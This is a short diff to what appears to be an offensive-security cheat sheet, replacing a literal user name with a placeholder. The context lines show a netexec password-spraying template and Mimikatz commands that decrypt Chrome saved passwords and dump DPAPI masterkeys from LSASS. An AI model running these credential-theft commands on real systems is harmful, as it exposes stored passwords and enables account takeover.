@@ -346,7 +346,7 @@ netexec <proto> TARGET_IP -u <user|userlist> -p <pass|passlist>
 
 ```powershell
 # Mimikatz — Chrome saved passwords
-mimikatz # dpapi::chrome /in:"C:\Users\user\AppData\Local\Google\Chrome\User Data\Default\Login Data" /unprotect
+mimikatz # dpapi::chrome /in:"C:\Users\<USER>\AppData\Local\Google\Chrome\User Data\Default\Login Data" /unprotect
 
 # Mimikatz — dump DPAPI masterkeys from LSASS
 mimikatz # sekurlsa::dpapi
